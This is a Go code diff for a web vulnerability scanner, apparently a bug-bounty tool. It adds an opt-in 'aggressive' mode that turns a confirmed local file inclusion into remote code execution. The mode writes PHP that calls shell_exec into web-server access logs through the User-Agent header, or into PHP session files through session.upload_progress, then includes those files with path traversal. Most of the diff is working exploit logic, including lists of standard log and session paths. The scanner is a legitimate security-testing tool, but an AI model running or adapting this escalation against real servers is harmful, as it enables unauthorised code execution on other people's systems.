@@ -28,11 +28,14 @@
 package lfirce
 
 import (
+	"bytes"
 	"context"
 	"crypto/rand"
+	"encoding/hex"
 	"fmt"
 	"io"
 	"math/big"
+	"mime/multipart"
 	"net/http"
 	"net/url"
 	"regexp"
@@ -43,6 +46,7 @@ import (
 	"bbtool/internal/htmlform"
 	"bbtool/internal/httpcheck"
 	"bbtool/internal/httpproxy"
+	"bbtool/internal/ratelimit"
 	"bbtool/internal/rawreq"
 )
 
@@ -133,7 +137,7 @@ func newClient(ctx context.Context) *http.Client {
 	httpproxy.Apply(ctx, transport)
 	return &http.Client{
 		Timeout:   15 * time.Second,
-		Transport: transport,
+		Transport: ratelimit.WrapTransport(ctx, transport),
 		CheckRedirect: func(req *http.Request, via []*http.Request) error {
 			if len(via) >= 5 {
 				return http.ErrUseLastResponse
@@ -172,7 +176,13 @@ func fetch(ctx context.Context, client *http.Client, method, targetURL string, b
 // responds with the same login-redirect regardless of the injected
 // path, masking any real LFI behavior on the actual authenticated
 // page.
-func Test(ctx context.Context, client *http.Client, pageURL string, onAttempt func(string)) []Finding {
+// aggressive gates the opt-in log-poisoning / PHP session.upload_progress
+// LFI->RCE escalation (the caller passes scope.EnableAggressiveExploit).
+// With aggressive=false behavior is identical to before: only the always-
+// safe php://input escalation is attempted, and a POST-form-field LFI
+// stays at confirmed file-read (High). See aggressiveLogSessionRCE's doc
+// comment for why these techniques are opt-in.
+func Test(ctx context.Context, client *http.Client, pageURL string, aggressive bool, onAttempt func(string)) []Finding {
 	u, err := url.Parse(pageURL)
 	if err != nil {
 		return nil
@@ -204,7 +214,7 @@ func Test(ctx context.Context, client *http.Client, pageURL string, onAttempt fu
 		if ctx.Err() != nil {
 			break
 		}
-		if f := testParam(ctx, client, u, vals, name, onAttempt); f != nil {
+		if f := testParam(ctx, client, u, vals, name, aggressive, onAttempt); f != nil {
 			out = append(out, *f)
 		}
 	}
@@ -232,7 +242,7 @@ func Test(ctx context.Context, client *http.Client, pageURL string, onAttempt fu
 // file-read is still reported at SeverityHigh, exactly like testParam's
 // own "escalation did not succeed" case already does for the
 // query-string path.
-func TestForm(ctx context.Context, client *http.Client, pageURL string, form htmlform.Form, onAttempt func(string)) []Finding {
+func TestForm(ctx context.Context, client *http.Client, pageURL string, form htmlform.Form, aggressive bool, onAttempt func(string)) []Finding {
 	actionURL, err := form.ResolveAction(pageURL)
 	if err != nil {
 		actionURL = pageURL
@@ -303,7 +313,7 @@ func TestForm(ctx context.Context, client *http.Client, pageURL string, form htm
 			if ctx.Err() != nil {
 				break
 			}
-			if f := testParam(ctx, client, u, vals, name, onAttempt); f != nil {
+			if f := testParam(ctx, client, u, vals, name, aggressive, onAttempt); f != nil {
 				out = append(out, *f)
 			}
 		}
@@ -315,17 +325,23 @@ func TestForm(ctx context.Context, client *http.Client, pageURL string, form htm
 		if ctx.Err() != nil {
 			break
 		}
-		if f := testFormFieldParam(ctx, client, actionURL, method, baseline, name, onAttempt); f != nil {
+		if f := testFormFieldParam(ctx, client, actionURL, method, baseline, name, aggressive, onAttempt); f != nil {
 			out = append(out, *f)
 		}
 	}
 	return out
 }
 
-// testFormFieldParam is testParam's POST-form-field sibling -- see
-// TestForm's own doc comment for why this deliberately never attempts
-// the php://input RCE escalation testParam's query-string path does.
-func testFormFieldParam(ctx context.Context, client *http.Client, actionURL, method string, baseline map[string]string, name string, onAttempt func(string)) *Finding {
+// testFormFieldParam is testParam's POST-form-field sibling. php://input
+// RCE escalation is structurally impossible here (see TestForm's own doc
+// comment: the field occupies the same POST body php://input would need
+// to read verbatim). Under aggressive mode only, it instead attempts
+// log-poisoning / PHP session.upload_progress escalation -- techniques
+// that deliver their PHP payload through a SEPARATE request (a poisoning
+// request), leaving this request's body free to carry only the include
+// path, so there's no body conflict. With aggressive=false it reports the
+// confirmed file-read (High) exactly as before.
+func testFormFieldParam(ctx context.Context, client *http.Client, actionURL, method string, baseline map[string]string, name string, aggressive bool, onAttempt func(string)) *Finding {
 	for _, tp := range traversalPayloads {
 		if ctx.Err() != nil {
 			return nil
@@ -357,6 +373,39 @@ func testFormFieldParam(ctx context.Context, client *http.Client, actionURL, met
 		body := string(raw)
 		if !tp.matches(body) {
 			continue
+		}
+
+		// Aggressive-only escalation: the field can't carry a php://input
+		// PHP body, so poison a separate sink (web-server access log via
+		// User-Agent, or a PHP session file) and include it through this
+		// same field. Confirmed only on the unique computed-product echo.
+		if aggressive {
+			include := func(includePath string) (string, string, string, error) {
+				iVals := url.Values{}
+				for k, v := range baseline {
+					iVals.Set(k, v)
+				}
+				iVals.Set(name, includePath)
+				ireq, ierr := http.NewRequestWithContext(ctx, method, actionURL, strings.NewReader(iVals.Encode()))
+				if ierr != nil {
+					return "", "", "", ierr
+				}
+				ireq.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+				iraw := rawreq.Capture(ireq)
+				iresp, ierr := client.Do(ireq)
+				if ierr != nil {
+					return "", "", "", ierr
+				}
+				ibody, ierr := io.ReadAll(io.LimitReader(iresp.Body, 256*1024))
+				iresp.Body.Close()
+				if ierr != nil {
+					return "", "", "", ierr
+				}
+				return string(ibody), iraw, actionURL, nil
+			}
+			if r := aggressiveLogSessionRCE(ctx, client, actionURL, tp.value, body, include, onAttempt); r != nil {
+				return buildLogSessionRCEFinding(name, "form field", r)
+			}
 		}
 
 		return &Finding{
@@ -401,7 +450,7 @@ func rceMarkerConfirmed(rceBody, expected, payload, baselineBody string) bool {
 	return strings.Contains(rceBody, expected)
 }
 
-func testParam(ctx context.Context, client *http.Client, u *url.URL, vals url.Values, name string, onAttempt func(string)) *Finding {
+func testParam(ctx context.Context, client *http.Client, u *url.URL, vals url.Values, name string, aggressive bool, onAttempt func(string)) *Finding {
 	for _, tp := range traversalPayloads {
 		if ctx.Err() != nil {
 			return nil
@@ -473,6 +522,28 @@ func testParam(ctx context.Context, client *http.Client, u *url.URL, vals url.Va
 			}
 		}
 
+		// Aggressive-only fallback: php://input didn't land (target may not
+		// be PHP, or restricts the wrapper), so try log-poisoning / PHP
+		// session.upload_progress escalation through this same parameter.
+		if aggressive {
+			include := func(includePath string) (string, string, string, error) {
+				iVals := url.Values{}
+				for k, v := range vals {
+					iVals[k] = v
+				}
+				iVals.Set(name, includePath)
+				iURL := *u
+				iURL.RawQuery = iVals.Encode()
+				_, ibody, iraw, ierr := fetch(ctx, client, http.MethodGet, iURL.String(), nil)
+				return ibody, iraw, iURL.String(), ierr
+			}
+			if r := aggressiveLogSessionRCE(ctx, client, u.String(), tp.value, body, include, onAttempt); r != nil {
+				f := buildLogSessionRCEFinding(name, "parameter", r)
+				f.LeakedContent = leakedEnviron
+				return f
+			}
+		}
+
 		return &Finding{
 			Title:    "Local File Inclusion confirmed in parameter " + name,
 			Severity: SeverityHigh, Exploited: true, LeakedContent: leakedEnviron,
@@ -523,4 +594,191 @@ func tryReadProcSelfEnviron(ctx context.Context, client *http.Client, u *url.URL
 		return ""
 	}
 	return body
+}
+
+// poisonableAccessLogSuffixes is a BOUNDED (never exhaustive) set of the
+// standard Linux web-server access-log paths an attacker-controlled
+// User-Agent header is written to verbatim (Apache's "combined" format
+// and nginx's default log_format both log it). Brute-forcing every
+// conceivable distro/vhost log path would be exactly the noisy, mostly-
+// wrong probing this package's doc comment warns against, so this stays
+// small and standard.
+var poisonableAccessLogSuffixes = []string{
+	"var/log/apache2/access.log",
+	"var/log/apache/access.log",
+	"var/log/httpd/access_log",
+	"var/log/nginx/access.log",
+}
+
+// sessionSaveDirSuffixes is the matching bounded set of standard PHP
+// session.save_path directories, for the session.upload_progress
+// poisoning technique (attempted only after log poisoning fails).
+var sessionSaveDirSuffixes = []string{
+	"var/lib/php/sessions",
+	"var/lib/php5/sessions",
+	"tmp",
+	"var/tmp",
+}
+
+// logPoisonResult carries what a confirmed aggressive LFI->RCE escalation
+// proved, so the two call sites (query-param and form-field) can build a
+// consistent Finding.
+type logPoisonResult struct {
+	technique   string // human-readable technique name for the finding
+	includePath string // the poisoned sink path that got included
+	phpPayload  string // the benign PHP marker snippet written into the sink
+	expected    string // the computed product echoed back by the real shell
+	rawReq      string // the raw include request (Repeater evidence)
+	includeURL  string // URL the include request hit
+}
+
+// aggressiveLogSessionRCE is the shared opt-in (aggressive-only) LFI->RCE
+// escalation used by both the query-param and POST-form-field paths. It
+// writes a benign PHP marker (shell_exec('echo $((a*b))'), echoing a
+// unique computed product) into a poisonable sink via a SEPARATE request
+// -- a web-server access log (via the User-Agent header) first, then a
+// PHP session file (via session.upload_progress) -- and then includes
+// that sink through the caller-supplied include closure. It returns a
+// result ONLY when the unique computed product is echoed back by a real
+// shell (rceMarkerConfirmed, which also re-verifies the product was
+// ABSENT from the clean LFI baseline), never on reflection or mere
+// acceptance; nil (nothing fired) is the common, correct outcome, since
+// both techniques are inherently distro/web-server/PHP-config dependent.
+//
+// Both techniques are Linux PHP techniques, so this returns nil
+// immediately unless the confirmed traversal was the /etc/passwd one
+// (its "etc/passwd" suffix is swapped for the log/session path at the
+// SAME, already-proven traversal depth -- the exact trick
+// tryReadProcSelfEnviron uses). A Windows win.ini LFI is skipped.
+func aggressiveLogSessionRCE(ctx context.Context, client *http.Client, poisonURL, confirmedTraversal, baselineBody string, include func(includePath string) (body, raw, includeURL string, err error), onAttempt func(string)) *logPoisonResult {
+	if !strings.Contains(confirmedTraversal, "etc/passwd") {
+		return nil
+	}
+
+	expr, expected := arithmeticMarker()
+	phpPayload := fmt.Sprintf("<?php echo shell_exec('echo %s'); ?>", expr)
+
+	tryInclude := func(suffix, technique string) *logPoisonResult {
+		includePath := strings.Replace(confirmedTraversal, "etc/passwd", suffix, 1)
+		body, raw, includeURL, err := include(includePath)
+		if err != nil {
+			return nil
+		}
+		if !rceMarkerConfirmed(body, expected, phpPayload, baselineBody) {
+			return nil
+		}
+		return &logPoisonResult{technique, includePath, phpPayload, expected, raw, includeURL}
+	}
+
+	// --- Web-server log poisoning (User-Agent -> access log) ---
+	if onAttempt != nil {
+		onAttempt("LFI confirmed -- aggressive mode: poisoning web-server access log via User-Agent, then including it")
+	}
+	if poisonUserAgent(ctx, client, poisonURL, phpPayload) == nil {
+		for _, suffix := range poisonableAccessLogSuffixes {
+			if ctx.Err() != nil {
+				return nil
+			}
+			if r := tryInclude(suffix, "web-server access-log poisoning (User-Agent)"); r != nil {
+				return r
+			}
+		}
+	}
+
+	// --- PHP session.upload_progress poisoning ---
+	if onAttempt != nil {
+		onAttempt("log poisoning did not confirm -- attempting PHP session.upload_progress poisoning")
+	}
+	sid := sessionID()
+	if poisonSessionUploadProgress(ctx, client, poisonURL, sid, phpPayload) == nil {
+		for _, dir := range sessionSaveDirSuffixes {
+			if ctx.Err() != nil {
+				return nil
+			}
+			if r := tryInclude(dir+"/sess_"+sid, "PHP session.upload_progress poisoning"); r != nil {
+				return r
+			}
+		}
+	}
+	return nil
+}
+
+// poisonUserAgent sends one request to targetURL with the benign PHP
+// marker as its User-Agent header, so a verbatim-logging web server
+// writes that PHP into its access log. Any response is discarded.
+func poisonUserAgent(ctx context.Context, client *http.Client, targetURL, phpPayload string) error {
+	req, err := http.NewRequestWithContext(ctx, http.MethodGet, targetURL, nil)
+	if err != nil {
+		return err
+	}
+	req.Header.Set("User-Agent", phpPayload)
+	resp, err := client.Do(req)
+	if err != nil {
+		return err
+	}
+	io.Copy(io.Discard, io.LimitReader(resp.Body, 4096))
+	resp.Body.Close()
+	return nil
+}
+
+// poisonSessionUploadProgress sends one multipart upload carrying a field
+// named exactly PHP_SESSION_UPLOAD_PROGRESS (whose value PHP persists
+// into the on-disk session file while the upload is in progress), under a
+// known PHPSESSID cookie so the resulting sess_<sid> file path is
+// predictable. A file part is included to actually trigger upload-
+// progress tracking. Benign payload only; any response is discarded.
+func poisonSessionUploadProgress(ctx context.Context, client *http.Client, targetURL, sid, phpPayload string) error {
+	var buf bytes.Buffer
+	mw := multipart.NewWriter(&buf)
+	if err := mw.WriteField("PHP_SESSION_UPLOAD_PROGRESS", phpPayload); err != nil {
+		return err
+	}
+	fw, err := mw.CreateFormFile("file", "x.txt")
+	if err != nil {
+		return err
+	}
+	fw.Write([]byte("x"))
+	mw.Close()
+
+	req, err := http.NewRequestWithContext(ctx, http.MethodPost, targetURL, &buf)
+	if err != nil {
+		return err
+	}
+	req.Header.Set("Content-Type", mw.FormDataContentType())
+	req.AddCookie(&http.Cookie{Name: "PHPSESSID", Value: sid})
+	resp, err := client.Do(req)
+	if err != nil {
+		return err
+	}
+	io.Copy(io.Discard, io.LimitReader(resp.Body, 4096))
+	resp.Body.Close()
+	return nil
+}
+
+// sessionID returns a random PHPSESSID-shaped value.
+func sessionID() string {
+	b := make([]byte, 8)
+	if _, err := rand.Read(b); err != nil {
+		return "bbtoolsess00000000"
+	}
+	return "bbtool" + hex.EncodeToString(b)
+}
+
+// buildLogSessionRCEFinding builds the Critical, confirmed-RCE finding for
+// a successful aggressive log/session escalation -- pointing at the exact
+// include request that returned the real computed command output.
+func buildLogSessionRCEFinding(name, locationDesc string, r *logPoisonResult) *Finding {
+	return &Finding{
+		Title:    "Remote code execution via LFI (" + r.technique + ") confirmed in " + locationDesc + " " + name,
+		Severity: SeverityCritical, Exploited: true,
+		Description: fmt.Sprintf("Local file inclusion was already confirmed in %s %q. Escalating under aggressive mode: a "+
+			"benign PHP marker (shell_exec('echo ...')) was written into a poisonable sink via %s, then included through "+
+			"the same %s by setting it to %q. The response contained %q -- the exact product of two randomly-chosen "+
+			"operands, a value that only appears if a real shell actually evaluated it -- confirming the server executed "+
+			"injected PHP that in turn ran an OS command, not inferred from a status code or reflected text.",
+			locationDesc, name, r.technique, locationDesc, r.includePath, r.expected),
+		Evidence: fmt.Sprintf("%s=%s -> included poisoned sink (%s), response contained %q (computed product, not a literal marker)",
+			name, r.includePath, r.technique, r.expected),
+		URL: r.includeURL, RawRequest: r.rawReq,
+	}
 }
